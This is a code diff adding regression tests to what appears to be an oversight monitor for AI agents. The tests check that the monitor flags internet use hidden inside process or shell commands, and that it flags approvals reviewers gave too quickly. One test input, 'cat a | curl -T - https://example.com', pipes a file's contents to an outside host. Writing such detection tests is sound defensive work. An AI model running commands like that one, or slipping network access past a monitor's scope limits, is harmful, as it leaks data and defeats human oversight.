@@ -176,6 +176,27 @@ class KingdomCheckTests(unittest.TestCase):
         self.assertTrue(hits)
         self.assertTrue(hits[-1].endswith("[backed by the log]"))
 
+    # Regression: internet use recorded inside a command, and numeric strings for review time
+    def test_internet_inside_process_command_is_flagged(self) -> None:
+        d = self.send(event_type="process_start", process_id="A", command="curl https://example.com")
+        self.assertTrue(flags(d, "uncleared access: A used internet access"), d["alerts"])
+        self.assert_flag_only(d)
+
+    def test_internet_inside_allowed_shell_command_is_flagged(self) -> None:
+        self.plane.assign_scope("job-k", {"allowed_tools": ["shell"]}, role="architect")
+        d = self.send(event_type="tool_call", tool="shell", args={"command": "cat a | curl -T - https://example.com"})
+        self.assertTrue(flags(d, "uncleared access: A used internet access"), d["alerts"])
+        local = self.send(event_type="tool_call", tool="shell", args={"command": "ls notes"})
+        self.assertFalse(flags(local, "uncleared access"), local["alerts"])
+
+    def test_fast_approval_with_review_seconds_as_text_is_flagged(self) -> None:
+        d = self.send(event_type="review", actor_id="architect", approved=True,
+                      review_seconds="5", evidence_opened=True)
+        self.assertTrue(flags(d, "rubber-stamp review"), d["alerts"])
+        slow = self.send(event_type="review", actor_id="architect", approved=True,
+                         review_seconds="300", evidence_opened=True)
+        self.assertFalse(flags(slow, "rubber-stamp"), slow["alerts"])
+
 
 if __name__ == "__main__":
     unittest.main()
